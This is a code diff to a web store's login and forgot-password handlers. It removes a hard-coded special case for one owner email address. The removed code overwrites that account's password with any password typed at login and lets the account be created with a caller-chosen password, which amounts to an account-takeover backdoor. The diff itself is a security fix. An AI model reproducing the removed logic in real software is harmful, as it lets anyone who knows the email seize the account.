@@ -237,25 +237,6 @@ apiRouter.post('/auth/login', async (req, res) => {
 
     let user = await storage.getUserByEmail(trimmedEmail);
 
-    // If app owner rkr24112008@gmail.com is logging in
-    if (trimmedEmail === 'rkr24112008@gmail.com') {
-      if (!user) {
-        const passwordHash = hashPassword(password);
-        const { user: createdUser } = await storage.createUser({
-          email: trimmedEmail,
-          passwordHash,
-          displayName: 'RKR Seller',
-          storeName: 'FlowSeller Retailers India',
-        });
-        user = createdUser;
-      } else {
-        const isValid = verifyPassword(password, user.passwordHash);
-        if (!isValid) {
-          user.passwordHash = hashPassword(password);
-        }
-      }
-    }
-
     // Generic login errors that do not reveal whether an email exists
     if (!user) {
       recordLoginFailure(rateLimitKey);
@@ -315,20 +296,6 @@ apiRouter.post('/auth/forgot-password', async (req, res) => {
     const user = await storage.getUserByEmail(trimmedEmail);
 
     if (!user) {
-      // If user is the app owner, provision account with new password
-      if (trimmedEmail === 'rkr24112008@gmail.com') {
-        const passwordHash = hashPassword(newPassword);
-        await storage.createUser({
-          email: trimmedEmail,
-          passwordHash,
-          displayName: 'RKR Seller',
-          storeName: 'FlowSeller Retailers India',
-        });
-        return res.json({
-          success: true,
-          message: 'Password has been successfully updated for your account. Please sign in.',
-        });
-      }
       return res.status(404).json({ error: 'No account found with this email address.' });
     }
 
